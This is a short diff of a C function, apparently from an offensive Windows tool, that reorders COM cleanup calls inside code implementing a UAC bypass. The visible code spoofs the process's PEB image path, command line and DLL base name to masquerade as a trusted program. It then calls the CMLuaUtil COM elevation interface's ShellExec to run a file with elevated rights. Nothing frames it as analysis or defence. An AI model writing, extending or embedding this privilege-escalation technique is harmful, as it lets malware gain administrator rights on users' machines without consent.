@@ -150,6 +150,8 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     pBindCtx->lpVtbl->Release(pBindCtx);
     
     if (FAILED(hrObj)) {
+        CoUninitialize();
+
         peb->ProcessParameters->ImagePathName = origImagePath;
         peb->ProcessParameters->CommandLine = origCommandLine;
 
@@ -158,8 +160,6 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
             UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
             *pBase = origBaseDllName;
         }
-
-        CoUninitialize();
 
         return FALSE;
     }
@@ -198,6 +198,8 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
     HRESULT hrExec = CMLuaUtil->lpVtbl->ShellExec(CMLuaUtil, wFile, pArgs, NULL, 0, nShowCmd);
     CMLuaUtil->lpVtbl->Release(CMLuaUtil);
 
+    CoUninitialize();
+
     peb->ProcessParameters->ImagePathName = origImagePath;
     peb->ProcessParameters->CommandLine = origCommandLine;
 
@@ -206,8 +208,6 @@ int InvokeComElevation(char* file, char* params, int nShowCmd) {
         UNICODE_STRING* pBase = (UNICODE_STRING*)&pSpoofed->Reserved4[0];
         *pBase = origBaseDllName;
     }
-
-    CoUninitialize();
 
     return (SUCCEEDED(hrExec));
 }
